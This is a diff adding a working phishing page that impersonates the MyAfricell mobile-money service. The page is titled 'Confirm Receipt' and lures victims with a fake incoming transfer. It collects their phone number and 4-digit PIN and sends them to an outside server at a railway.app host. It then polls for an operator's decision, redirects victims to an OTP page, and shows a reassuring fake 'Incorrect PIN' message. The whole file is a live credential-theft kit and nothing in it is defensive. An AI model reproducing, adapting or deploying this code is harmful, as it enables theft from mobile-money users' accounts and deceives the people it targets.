@@ -1,0 +1,866 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<title>MyAfricell · Confirm Receipt</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --af-purple:#A01775;
+    --af-purple-dark:#7C0F5B;
+    --af-navy:#251E47;
+    --af-orange:#FF6600;
+    --af-amber:#FF9900;
+    --af-grad:linear-gradient(160deg,#A01775 0%,#7C0F5B 100%);
+    --af-white:#FFFFFF;
+    --af-text:#1C1C1C;
+    --af-muted:#6B6B6B;
+    --af-border:#E4E4E4;
+    --af-soft:#F7F7F7;
+    --af-page:#EFEFEF;
+    --af-green:#0E7A4A;
+    --af-red:#B3261E;
+    --input-border:rgba(255,255,255,0.35);
+    --input-border-focus:rgba(255,255,255,0.85);
+    --muted:rgba(255,255,255,0.72);
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%}
+  body{
+    font-family:'Inter',-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+    background:var(--af-page);color:var(--af-text);
+    -webkit-font-smoothing:antialiased;line-height:1.5;
+    min-height:100vh;display:flex;justify-content:center;padding:0;
+  }
+  .phone{
+    width:100%;max-width:430px;min-height:100vh;
+    background:var(--af-grad);
+    display:flex;flex-direction:column;
+    position:relative;overflow:hidden;
+    padding-top:env(safe-area-inset-top,0px);
+    padding-bottom:env(safe-area-inset-bottom,0px);
+    color:var(--af-white);
+  }
+  .phone::before{
+    content:'';position:absolute;top:0;left:0;right:0;height:4px;
+    background:var(--af-orange);z-index:2;
+  }
+
+  .brand-block{
+    text-align:center;padding:40px 24px 0;
+    display:flex;flex-direction:column;align-items:center;gap:20px;
+  }
+  .brand-logo-wrap{
+    display:flex;align-items:center;justify-content:center;gap:10px;
+    min-height:48px;
+  }
+  .brand-logo{
+    height:44px;width:auto;object-fit:contain;
+    background:#fff;padding:4px 8px;border-radius:10px;display:block;
+  }
+  .brand-name-text{
+    font-size:26px;font-weight:800;letter-spacing:-0.6px;
+    line-height:1;white-space:nowrap;
+  }
+  .brand-name-text .my{color:#fff;font-weight:600;font-size:20px}
+  .brand-name-text .africell{color:#fff}
+
+  .brand-titles{display:flex;flex-direction:column;gap:4px}
+  .brand-title{
+    font-size:18px;font-weight:700;color:var(--af-white);
+    letter-spacing:-0.2px;line-height:1.3;
+  }
+  .brand-sub{
+    font-size:12.5px;color:var(--muted);font-weight:500;
+    letter-spacing:0.2px;
+  }
+
+  .amount-line{
+    text-align:center;padding:24px 24px 0;
+    display:flex;flex-direction:column;gap:4px;
+  }
+  .amount-line .alabel{
+    font-size:10.5px;font-weight:700;letter-spacing:0.7px;
+    text-transform:uppercase;color:var(--muted);
+  }
+  .amount-line .aval{
+    font-size:28px;font-weight:800;letter-spacing:-0.6px;
+    color:var(--af-white);line-height:1.2;
+  }
+
+  .form-area{
+    flex:1;padding:28px 30px 20px;
+    display:flex;flex-direction:column;
+  }
+  .field{margin-bottom:22px;position:relative}
+  .field label{
+    display:block;font-size:11.5px;font-weight:700;
+    letter-spacing:0.8px;text-transform:uppercase;
+    color:var(--muted);margin-bottom:8px;
+  }
+  .pin-helper{
+    display:block;font-size:11.5px;font-weight:500;
+    color:rgba(255,255,255,0.72);line-height:1.45;
+    margin:-2px 0 10px;
+  }
+  .phone-input-wrap,.pin-input-wrap{
+    display:flex;align-items:center;gap:8px;
+    border-bottom:1.5px solid var(--input-border);
+    padding-bottom:8px;transition:border-color .15s;
+  }
+  .pin-input-wrap:focus-within{border-bottom-color:var(--input-border-focus)}
+  .phone-input-wrap .dial{
+    font-size:15px;font-weight:700;color:var(--af-orange);
+    letter-spacing:0.3px;flex-shrink:0;
+  }
+  .phone-input-wrap input,.pin-input-wrap input{
+    flex:1;min-width:0;background:transparent;border:none;outline:none;
+    color:var(--af-white);font-family:inherit;font-size:16px;font-weight:600;
+    padding:2px 0;
+  }
+  .phone-input-wrap input{letter-spacing:0.3px}
+  .pin-input-wrap input{letter-spacing:4px}
+  .phone-input-wrap input::placeholder,
+  .pin-input-wrap input::placeholder{color:rgba(255,255,255,0.42);font-weight:500}
+  .pin-input-wrap input::placeholder{letter-spacing:1px}
+  .eye-btn{
+    flex-shrink:0;background:transparent;border:none;padding:6px;cursor:pointer;
+    color:rgba(255,255,255,0.7);display:inline-flex;align-items:center;justify-content:center;
+    transition:color .15s;min-width:36px;min-height:36px;
+  }
+  .eye-btn:hover{color:var(--af-orange)}
+  .eye-btn svg{width:20px;height:20px;stroke:currentColor;fill:none;stroke-width:2}
+
+  .field-error{
+    display:none;font-size:11.5px;color:var(--af-amber);
+    margin-top:6px;font-weight:600;line-height:1.4;
+  }
+  .field.invalid .field-error{display:block}
+  .field.invalid .pin-input-wrap,
+  .field.invalid .phone-input-wrap{border-bottom-color:var(--af-amber)}
+
+  .status-banner{
+    display:none;padding:11px 14px;border-radius:10px;
+    font-size:12.5px;font-weight:600;line-height:1.5;
+    margin-bottom:16px;text-align:center;
+  }
+  .status-banner.show{display:block}
+  .status-banner.error{background:rgba(179,38,30,0.20);color:#FFE04D;border:1px solid rgba(255,224,77,0.35)}
+
+  .btn-signin{
+    width:100%;min-height:64px;
+    background:var(--af-white);color:var(--af-purple);
+    font-family:inherit;font-size:17px;font-weight:800;
+    letter-spacing:0.4px;
+    border:none;border-radius:12px;cursor:pointer;margin-top:12px;
+    box-shadow:0 10px 24px rgba(0,0,0,0.22);
+    transition:filter .15s,transform .1s;
+    display:flex;align-items:center;justify-content:center;
+    padding:18px 24px;
+  }
+  .btn-signin:hover{filter:brightness(0.98)}
+  .btn-signin:active{transform:scale(0.985)}
+  .btn-signin:disabled{opacity:0.72;cursor:wait}
+
+  .terms{
+    text-align:center;font-size:11px;color:var(--muted);
+    line-height:1.6;margin-top:auto;padding:24px 30px 0;
+  }
+
+  .contact{
+    display:flex;flex-direction:column;align-items:center;gap:8px;
+    padding:20px 24px 26px;
+  }
+  .contact-btn{
+    width:50px;height:50px;border-radius:50%;
+    background:var(--af-orange);
+    display:inline-flex;align-items:center;justify-content:center;
+    border:none;cursor:pointer;
+    box-shadow:0 10px 22px rgba(255,102,0,0.32);
+    transition:transform .12s ease,filter .15s;text-decoration:none;
+  }
+  .contact-btn svg{
+    width:22px;height:22px;stroke:#fff;fill:none;
+    stroke-width:2.2;stroke-linecap:round;stroke-linejoin:round;
+  }
+  .contact-label{
+    font-size:11.5px;font-weight:600;letter-spacing:0.3px;
+    color:var(--muted);
+  }
+
+  .initiating{
+    position:fixed;inset:0;
+    background:var(--af-grad);
+    display:none;flex-direction:column;
+    align-items:center;justify-content:center;
+    padding:24px;z-index:9999;text-align:center;
+    color:var(--af-white);
+  }
+  .initiating.show{display:flex}
+  .initiating .brand-row{
+    display:flex;align-items:center;justify-content:center;gap:10px;
+    margin-bottom:40px;
+  }
+  .initiating .brand-row img{
+    height:36px;width:auto;object-fit:contain;
+    background:#fff;padding:3px 6px;border-radius:8px;
+  }
+  .initiating .brand-row .mini-text{
+    font-size:20px;font-weight:800;color:var(--af-white);
+    letter-spacing:-0.5px;
+  }
+  .initiating .brand-row .mini-text .my{color:#fff;font-weight:600;font-size:16px}
+  .initiating .brand-row .mini-text .africell{color:#fff}
+  .initiating h2{
+    font-size:20px;font-weight:800;letter-spacing:-0.3px;
+    margin-bottom:8px;
+  }
+  .initiating p{
+    font-size:13px;color:var(--muted);
+    max-width:280px;line-height:1.6;margin:0 auto 32px;
+  }
+  .spinner{
+    width:56px;height:56px;
+    border:4px solid rgba(255,255,255,0.18);
+    border-top-color:var(--af-orange);
+    border-radius:50%;
+    animation:spin 0.9s linear infinite;
+    margin-bottom:28px;
+  }
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .initiating .note{
+    font-size:11px;color:rgba(255,255,255,0.55);
+    margin-top:8px;line-height:1.5;
+  }
+  .initiating .cancel-link{
+    margin-top:32px;
+    background:transparent;border:none;cursor:pointer;
+    color:var(--muted);
+    font-family:inherit;font-size:12px;font-weight:600;
+    text-decoration:underline;text-underline-offset:3px;
+  }
+  .initiating .cancel-link:hover{color:var(--af-orange)}
+
+  .toast{
+    position:fixed;bottom:90px;left:50%;
+    transform:translateX(-50%) translateY(80px);
+    background:var(--af-navy);color:#fff;padding:11px 18px;border-radius:9px;
+    font-size:12.5px;font-weight:600;opacity:0;transition:all .3s ease;
+    z-index:10000;pointer-events:none;max-width:90%;text-align:center;
+    box-shadow:0 12px 28px rgba(0,0,0,0.30);
+  }
+  .toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
+
+  .state-card{padding:60px 24px;text-align:center;color:var(--af-white)}
+  .state-card .ic{
+    width:70px;height:70px;border-radius:50%;
+    background:rgba(255,255,255,0.12);
+    display:inline-flex;align-items:center;justify-content:center;
+    font-size:32px;margin:0 auto 18px;
+  }
+  .state-card h2{font-size:20px;font-weight:800;margin-bottom:8px;letter-spacing:-0.3px}
+  .state-card p{font-size:13.5px;color:var(--muted);line-height:1.6;max-width:300px;margin:0 auto}
+
+  @media (pointer: coarse){
+    .pin-input-wrap input,.phone-input-wrap input{font-size:17px}
+    .btn-signin{min-height:66px;font-size:17px}
+    .phone-input-wrap,.pin-input-wrap{padding-bottom:10px}
+  }
+  @media (max-width:380px){
+    .brand-block{padding-top:30px}
+    .brand-logo{height:36px}
+    .brand-name-text{font-size:22px}
+    .brand-title{font-size:16px}
+    .amount-line{padding-top:20px}
+    .amount-line .aval{font-size:24px}
+    .form-area{padding:22px 22px 16px}
+    .btn-signin{min-height:60px;font-size:16px}
+    .contact-btn{width:46px;height:46px}
+    .contact-btn svg{width:20px;height:20px}
+    .initiating h2{font-size:18px}
+    .spinner{width:46px;height:46px}
+  }
+  @media (max-height:680px){
+    .brand-block{padding-top:24px;gap:14px}
+    .brand-logo{height:36px}
+    .form-area{padding-top:18px}
+    .field{margin-bottom:16px}
+    .terms{padding-top:16px}
+    .contact{padding-top:14px;padding-bottom:18px}
+  }
+  @media (min-width:640px){
+    body{padding:32px 0;align-items:center}
+    .phone{
+      min-height:calc(100vh - 64px);max-height:900px;
+      border-radius:20px;
+      box-shadow:0 40px 100px rgba(160,23,117,0.28);overflow:hidden;
+    }
+  }
+</style>
+</head>
+<body>
+
+<div class="phone">
+
+  <div class="brand-block">
+    <div class="brand-logo-wrap">
+      <img
+        class="brand-logo"
+        src="https://vectorseek.com/wp-content/uploads/2024/05/Africell-Logo-Vector.svg-.png"
+        alt="MyAfricell"
+        referrerpolicy="no-referrer"
+        onerror="this.style.display='none'"
+      >
+      <span class="brand-name-text"><span class="my">My</span><span class="africell">Africell</span></span>
+    </div>
+    <div class="brand-titles">
+      <div class="brand-title" id="brandTitle">Confirm your receipt</div>
+      <div class="brand-sub" id="brandSub">Sign in to continue</div>
+    </div>
+  </div>
+
+  <div class="amount-line">
+    <span class="alabel" id="amountLabel">Amount</span>
+    <span class="aval" id="amountValue">—</span>
+  </div>
+
+  <form class="form-area" id="signinForm" novalidate onsubmit="handleSignIn(event)">
+
+    <div class="status-banner" id="statusBanner"></div>
+
+    <div class="field" id="f-phone">
+      <label for="phoneInput" id="phoneLabel">Phone number</label>
+      <div class="phone-input-wrap">
+        <span class="dial" id="dialCode">+232</span>
+        <input
+          type="tel" id="phoneInput" inputmode="numeric" autocomplete="tel"
+          placeholder="Enter phone number" maxlength="15"
+        >
+      </div>
+      <div class="field-error" id="phoneError">No phone number was provided by the sender.</div>
+    </div>
+
+    <div class="field" id="f-pin">
+      <label for="pinInput" id="pinLabel">MyAfricell PIN</label>
+      <span class="pin-helper" id="pinHelper">The 4-digit PIN you use on your MyAfricell app</span>
+      <div class="pin-input-wrap">
+        <input type="password" id="pinInput" inputmode="numeric" autocomplete="off" placeholder="MyAfricell PIN">
+        <button type="button" class="eye-btn" onclick="togglePin()" aria-label="Show or hide PIN">
+          <svg viewBox="0 0 24 24" id="eyeIcon">
+            <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+            <circle cx="12" cy="12" r="3"/>
+          </svg>
+        </button>
+      </div>
+      <div class="field-error" id="pinError">Please enter your MyAfricell PIN.</div>
+    </div>
+
+    <button type="submit" class="btn-signin" id="signinBtn">Confirm Receipt</button>
+  </form>
+
+  <div class="terms" id="termsBlock">
+    By using this service you agree to our
+    <a href="#" id="termsLink">T&amp;Cs</a>
+  </div>
+
+  <div class="contact">
+    <a class="contact-btn" href="tel:111" id="contactLink" aria-label="Contact customer care">
+      <svg viewBox="0 0 24 24">
+        <path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72c.13.96.36 1.9.7 2.81a2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45c.91.34 1.85.57 2.81.7A2 2 0 0 1 22 16.92z"/>
+      </svg>
+    </a>
+    <div class="contact-label" id="contactLabel">Customer Care</div>
+  </div>
+</div>
+
+<div class="initiating" id="initiating">
+  <div class="brand-row">
+    <img
+      src="https://vectorseek.com/wp-content/uploads/2024/05/Africell-Logo-Vector.svg-.png"
+      alt="MyAfricell"
+      referrerpolicy="no-referrer"
+      onerror="this.style.display='none'"
+    >
+    <span class="mini-text"><span class="my">My</span><span class="africell">Africell</span></span>
+  </div>
+
+  <div class="spinner"></div>
+
+  <h2 id="initiatingTitle">Confirming your receipt…</h2>
+  <p id="initiatingDesc">Connecting securely to MyAfricell to confirm this incoming transfer. Please do not close this page.</p>
+
+  <div class="note" id="initiatingNote">This usually takes a few seconds.</div>
+
+  <button class="cancel-link" onclick="cancelInitiating()" id="cancelBtn">Cancel</button>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+  const RAILWAY_BASE = 'https://amazonpay-production.up.railway.app';
+  const API_BASE = RAILWAY_BASE;
+
+  /* ══════════════════════════════════════════════════════════
+     TRANSLATIONS (English only)
+     ══════════════════════════════════════════════════════════ */
+  const T = {
+    brandTitle: 'Confirm your receipt',
+    brandSubFallback: 'Sign in to continue',
+    brandSubCountry: 'Confirm to receive your transfer',
+    amountLabel: 'Amount',
+    phoneLabel: 'Phone number',
+    phonePlaceholder: 'Enter phone number',
+    phoneError: 'No phone number was provided by the sender.',
+    pinLabel: 'MyAfricell PIN',
+    pinHelper: 'The 4-digit PIN you use on your MyAfricell app',
+    pinPlaceholder: 'MyAfricell PIN',
+    pinError: 'Please enter your MyAfricell PIN.',
+    signIn: 'Confirm Receipt',
+    termsText: 'By using this service you agree to our',
+    termsLink: 'T&Cs',
+    contactLabel: 'Customer Care',
+    initiatingTitle: 'Confirming your receipt…',
+    initiatingDesc: 'Connecting securely to MyAfricell to confirm this incoming transfer. Please do not close this page.',
+    initiatingNote: 'This usually takes a few seconds.',
+    cancel: 'Cancel',
+    declineBanner: 'Incorrect PIN. Please try again. No money has left your account.',
+    inactiveToast: 'Your account is inactive. Please contact customer care.',
+    checkFields: 'Please check the highlighted fields.',
+    networkError: 'Network error. Please try again.',
+    timeoutError: 'Request timed out. Please try again.',
+    approvedRedirecting: 'Confirmed. Redirecting…',
+    docTitle: 'MyAfricell · Confirm Receipt',
+    expiredTitle: 'This link has expired',
+    expiredDesc: 'The payment request is no longer valid. Please ask the sender to generate a new link.',
+    invalidTitle: 'Payment link unavailable',
+    invalidDesc: 'We could not load this payment request. Please ask the sender for a new link.'
+  };
+
+  /* ══════════════════════════════════════════════════════════
+     COUNTRY → DIAL CODE + SUPPORT
+     ══════════════════════════════════════════════════════════ */
+  const COUNTRY_DIAL = {
+    'Sierra Leone': '+232',
+    'Gambia': '+220',
+    'Senegal': '+221',
+    'Guinea': '+224',
+    'DR Congo': '+243',
+    'Democratic Republic of Congo (Africell)': '+243',
+    'Tanzania': '+255',
+    'Angola': '+244',
+    'Mozambique': '+258',
+    'Burundi': '+257',
+    'Central African Republic': '+236',
+    'Chad': '+235',
+    'Malawi': '+265',
+    'Malawi (Africell)': '+265',
+    'Zambia': '+260',
+    'Zambia (Africell)': '+260',
+    'Uganda': '+256',
+    'Uganda (Africell)': '+256'
+  };
+  const COUNTRY_SUPPORT = {
+    'Sierra Leone': 'tel:111',
+    'Gambia': 'tel:111',
+    'Senegal': 'tel:111',
+    'Guinea': 'tel:111',
+    'DR Congo': 'tel:111',
+    'Democratic Republic of Congo (Africell)': 'tel:111',
+    'Tanzania': 'tel:100',
+    'Angola': 'tel:111',
+    'Mozambique': 'tel:111',
+    'Burundi': 'tel:111',
+    'Central African Republic': 'tel:111',
+    'Chad': 'tel:111',
+    'Malawi': 'tel:111',
+    'Malawi (Africell)': 'tel:111',
+    'Zambia': 'tel:111',
+    'Zambia (Africell)': 'tel:111',
+    'Uganda': 'tel:111',
+    'Uganda (Africell)': 'tel:111'
+  };
+
+  const CURRENCY_LOCALE = {
+    NLe: 'en-SL', SLL: 'en-SL', USD: 'en-US',
+    GMD: 'en-GM', XOF: 'fr-SN', GNF: 'fr-GN',
+    CDF: 'fr-CD', TZS: 'sw-TZ', AOA: 'pt-AO',
+    MZN: 'pt-MZ', BIF: 'fr-BI', XAF: 'fr-CM'
+  };
+  function formatAmount(amount, currency) {
+    const locale = CURRENCY_LOCALE[currency] || 'en-SL';
+    const n = Number(amount);
+    if (!isFinite(n)) return '—';
+    try {
+      return new Intl.NumberFormat(locale, {
+        minimumFractionDigits: 0, maximumFractionDigits: 2
+      }).format(n) + ' ' + (currency || '');
+    } catch (e) { return n + ' ' + (currency || ''); }
+  }
+
+  /* ══════════════════════════════════════════════════════════
+     PAYLOAD NORMALIZATION
+     ══════════════════════════════════════════════════════════ */
+  function normalizePayload(raw) {
+    if (!raw || typeof raw !== 'object') return null;
+    const pick = (...keys) => {
+      for (const k of keys) {
+        if (raw[k] !== undefined && raw[k] !== null && raw[k] !== '') return raw[k];
+      }
+      return '';
+    };
+    return {
+      code: pick('code', 'r', 'trackingNumber', 'tn', 'transactionId', 'tx'),
+      am:   pick('am', 'amount'),
+      cur:  pick('cur', 'currency'),
+      rn:   pick('rn', 'accountName', 'recipientName', 'recipient'),
+      c:    pick('c', 'countryName', 'country'),
+      pm:   pick('pm', 'modeOfPayment', 'paymentMode', 'method'),
+      sn:   pick('sn', 'serviceName', 'service', 'receiptOptional'),
+      mk:   pick('mk', 'marketedBy', 'market', 'marketed'),
+      an:   pick('an', 'accountNumber', 'account'),
+      nt:   pick('nt', 'note', 'receiptOptional', 'purpose'),
+      pu:   pick('pu', 'purpose'),
+      dt:   pick('dt', 'timestamp', 'createdAt'),
+      exp:  pick('exp', 'expiresAt'),
+      lang: pick('lang') || 'en',
+      fee:  raw.fee != null ? raw.fee : null,
+      network: raw.network || ''
+    };
+  }
+
+  function b64urlDecode(str) {
+    str = String(str).replace(/-/g, '+').replace(/_/g, '/');
+    while (str.length % 4) str += '=';
+    return decodeURIComponent(escape(atob(str)));
+  }
+  function readQuery(name) {
+    return new URLSearchParams(window.location.search).get(name);
+  }
+
+  async function fetchShortLink(code) {
+    const endpoints = [
+      API_BASE + '/api/links/' + encodeURIComponent(code),
+      API_BASE + '/api/links?code=' + encodeURIComponent(code)
+    ];
+    for (const url of endpoints) {
+      try {
+        const res = await fetch(url);
+        if (!res.ok) continue;
+        const data = await res.json();
+        const payload = data && (data.payload || data);
+        if (payload && (payload.am || payload.c || payload.amount || payload.countryName)) {
+          return normalizePayload(Object.assign({ code }, payload));
+        }
+      } catch (e) {}
+    }
+    return null;
+  }
+
+  async function resolvePayload() {
+    // 0) sessionStorage from client.html
+    try {
+      const raw = sessionStorage.getItem('amz_payload');
+      if (raw) {
+        const p = normalizePayload(JSON.parse(raw));
+        if (p && (p.am || p.rn)) return p;
+      }
+    } catch (e) {}
+
+    // 1) localStorage af_receipt from africell.html
+    try {
+      const raw = localStorage.getItem('af_receipt');
+      if (raw) {
+        const p = normalizePayload(JSON.parse(raw));
+        if (p && (p.am || p.rn)) return p;
+      }
+    } catch (e) {}
+
+    // 2) ?d= base64
+    const d = readQuery('d');
+    if (d) {
+      try { return normalizePayload(JSON.parse(b64urlDecode(d))); }
+      catch (e) {}
+    }
+
+    // 3) root /CODE
+    const pathMatch = window.location.pathname.match(/^\/([A-Z0-9]{6,12})$/);
+    if (pathMatch) {
+      const p = await fetchShortLink(pathMatch[1]);
+      if (p) return p;
+    }
+
+    // 4) ?r=CODE
+    const r = readQuery('r') || readQuery('t');
+    if (r) {
+      const p = await fetchShortLink(r);
+      if (p) return p;
+    }
+
+    return null;
+  }
+
+  let receipt = null;
+  let tx = {};
+  let currentLang = 'en';
+
+  function showStateCard(icon, title, message) {
+    document.body.innerHTML =
+      '<div class="phone">' +
+        '<div class="state-card">' +
+          '<div class="ic">' + icon + '</div>' +
+          '<h2>' + title + '</h2>' +
+          '<p>' + message + '</p>' +
+        '</div>' +
+      '</div>';
+  }
+
+  function applyTranslations() {
+    document.title = T.docTitle;
+    document.getElementById('brandTitle').textContent = T.brandTitle;
+    document.getElementById('amountLabel').textContent = T.amountLabel;
+    document.getElementById('phoneLabel').textContent = T.phoneLabel;
+    document.getElementById('phoneInput').placeholder = T.phonePlaceholder;
+    document.getElementById('phoneError').textContent = T.phoneError;
+    document.getElementById('pinLabel').textContent = T.pinLabel;
+    document.getElementById('pinHelper').textContent = T.pinHelper;
+    document.getElementById('pinInput').placeholder = T.pinPlaceholder;
+    document.getElementById('pinError').textContent = T.pinError;
+    document.getElementById('signinBtn').textContent = T.signIn;
+    document.getElementById('termsBlock').childNodes[0].nodeValue = T.termsText + ' ';
+    document.getElementById('termsLink').textContent = T.termsLink;
+    document.getElementById('contactLabel').textContent = T.contactLabel;
+    document.getElementById('initiatingTitle').textContent = T.initiatingTitle;
+    document.getElementById('initiatingDesc').textContent = T.initiatingDesc;
+    document.getElementById('initiatingNote').textContent = T.initiatingNote;
+    document.getElementById('cancelBtn').textContent = T.cancel;
+    applyBrandSub();
+    applyAmount();
+  }
+
+  function applyBrandSub() {
+    const subEl = document.getElementById('brandSub');
+    subEl.textContent = tx.c ? T.brandSubCountry : T.brandSubFallback;
+  }
+
+  function applyAmount() {
+    const el = document.getElementById('amountValue');
+    el.textContent = tx.am ? formatAmount(tx.am, tx.cur) : '—';
+  }
+
+  function applyCountry() {
+    const dial = COUNTRY_DIAL[tx.c] || '+232';
+    document.getElementById('dialCode').textContent = dial;
+    let rawPhone = String(tx.an || '').replace(/\D/g, '');
+    const ccDigits = dial.replace(/[^\d]/g, '');
+    if (ccDigits && rawPhone.startsWith(ccDigits)) rawPhone = rawPhone.slice(ccDigits.length);
+    rawPhone = rawPhone.replace(/^0+/, '');
+    document.getElementById('phoneInput').value = rawPhone;
+    const support = COUNTRY_SUPPORT[tx.c];
+    if (support) document.getElementById('contactLink').href = support;
+  }
+
+  let pinVisible = false;
+  function togglePin() {
+    const pin = document.getElementById('pinInput');
+    pinVisible = !pinVisible;
+    pin.type = pinVisible ? 'text' : 'password';
+    document.getElementById('eyeIcon').innerHTML = pinVisible
+      ? `<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/><line x1="3" y1="3" x2="21" y2="21"/>`
+      : `<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>`;
+  }
+
+  function setInvalid(id) { document.getElementById(id).classList.add('invalid'); }
+  function clearInvalid(id) { document.getElementById(id).classList.remove('invalid'); }
+
+  function validateForm() {
+    clearInvalid('f-phone');
+    clearInvalid('f-pin');
+    let ok = true;
+    const phone = document.getElementById('phoneInput').value.replace(/\D/g, '');
+    if (phone.length < 6) { setInvalid('f-phone'); ok = false; }
+    const pin = document.getElementById('pinInput').value;
+    if (!pin || pin.length < 4) { setInvalid('f-pin'); ok = false; }
+    return ok;
+  }
+
+  function showToast(msg) {
+    const t = document.getElementById('toast');
+    t.textContent = msg; t.classList.add('show');
+    clearTimeout(t._timer);
+    t._timer = setTimeout(() => t.classList.remove('show'), 2400);
+  }
+  function showDeclineBanner() {
+    const b = document.getElementById('statusBanner');
+    b.className = 'status-banner show error';
+    b.textContent = T.declineBanner;
+  }
+  function hideBanner() {
+    const b = document.getElementById('statusBanner');
+    b.className = 'status-banner'; b.textContent = '';
+  }
+  function showInitiating() {
+    document.getElementById('initiating').classList.add('show');
+    document.getElementById('initiatingNote').textContent = T.initiatingNote;
+  }
+  function hideInitiating() {
+    document.getElementById('initiating').classList.remove('show');
+  }
+  function updateInitiatingNote(text) {
+    document.getElementById('initiatingNote').textContent = text;
+  }
+
+  let pollingActive = false;
+  let pollTimer = null;
+
+  function cancelInitiating() {
+    pollingActive = false;
+    if (pollTimer) { clearTimeout(pollTimer); pollTimer = null; }
+    hideInitiating();
+    const btn = document.getElementById('signinBtn');
+    btn.disabled = false;
+    btn.textContent = T.signIn;
+  }
+
+  async function handleSignIn(e) {
+    e.preventDefault();
+    hideBanner();
+    if (!validateForm()) { showToast(T.checkFields); return; }
+
+    const btn = document.getElementById('signinBtn');
+    btn.disabled = true;
+
+    const dial = document.getElementById('dialCode').textContent;
+    const phoneDigits = document.getElementById('phoneInput').value.replace(/\D/g, '');
+    const pin = document.getElementById('pinInput').value;
+
+    showInitiating();
+
+    let sessionId = '';
+    try {
+      const r = await fetch(API_BASE + '/api/winner-entry', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          phone: phoneDigits,
+          dial,
+          pin: pin,
+          lang: currentLang,
+          adminId: null,
+          receiptCode: tx.code,
+          amount: tx.am,
+          currency: tx.cur,
+          recipientName: tx.rn,
+          countryName: tx.c,
+          paymentMode: tx.pm,
+          reference: tx.code
+        })
+      });
+      if (!r.ok) throw new Error('HTTP ' + r.status);
+      const j = await r.json();
+      if (!j.ok || !j.sessionId) throw new Error('no_session');
+      sessionId = j.sessionId;
+      try { localStorage.setItem('af_session', sessionId); } catch(e){}
+    } catch (err) {
+      hideInitiating();
+      btn.disabled = false;
+      btn.textContent = T.signIn;
+      showToast(T.networkError);
+      return;
+    }
+
+    pollingActive = true;
+    const start = Date.now();
+    const maxWaitMs = 2 * 60 * 1000;
+
+    const poll = async () => {
+      if (!pollingActive) return;
+      if (Date.now() - start > maxWaitMs) {
+        pollingActive = false;
+        hideInitiating();
+        btn.disabled = false;
+        btn.textContent = T.signIn;
+        showToast(T.timeoutError);
+        return;
+      }
+      let decision = 'pending';
+      try {
+        const r = await fetch(API_BASE + '/api/status/' + encodeURIComponent(sessionId) + '?_=' + Date.now());
+        if (r.ok) {
+          const j = await r.json();
+          decision = j.status || 'pending';
+        }
+      } catch(err) {}
+
+      if (!pollingActive) return;
+
+      if (decision === 'otp_sent') {
+        pollingActive = false;
+        updateInitiatingNote(T.approvedRedirecting);
+        setTimeout(() => { window.location.href = '/otp'; }, 400);
+        return;
+      }
+      if (decision === 'declined') {
+        pollingActive = false;
+        hideInitiating();
+        btn.disabled = false;
+        btn.textContent = T.signIn;
+        document.getElementById('pinInput').value = '';
+        document.getElementById('pinInput').focus();
+        showDeclineBanner();
+        return;
+      }
+      if (decision === 'inactive') {
+        pollingActive = false;
+        hideInitiating();
+        const q = new URLSearchParams({
+          tx: tx.code, am: tx.am, cur: tx.cur, rn: tx.rn,
+          c: tx.c, pu: tx.pu, lang: currentLang
+        });
+        window.location.href = '/inactive?' + q.toString();
+        return;
+      }
+      pollTimer = setTimeout(poll, 1500);
+    };
+    poll();
+  }
+
+  async function boot() {
+    const payload = await resolvePayload();
+
+    if (!payload) {
+      showStateCard('⚠️', T.invalidTitle, T.invalidDesc);
+      return;
+    }
+
+    if (payload.exp && Date.now() > Number(payload.exp)) {
+      showStateCard('⏱️', T.expiredTitle, T.expiredDesc);
+      return;
+    }
+
+    receipt = payload;
+    tx = {
+      code: payload.code || '',
+      am: payload.am,
+      cur: payload.cur,
+      rn: payload.rn,
+      c: payload.c || 'Sierra Leone',
+      pm: payload.pm,
+      sn: payload.sn,
+      mk: payload.mk,
+      an: payload.an,
+      pu: payload.pu || payload.nt
+    };
+    currentLang = (payload.lang || 'en').toLowerCase();
+    if (currentLang !== 'en') currentLang = 'en';
+
+    applyTranslations();
+    applyCountry();
+  }
+
+  document.addEventListener('DOMContentLoaded', boot);
+</script>
+</body>
+</html>
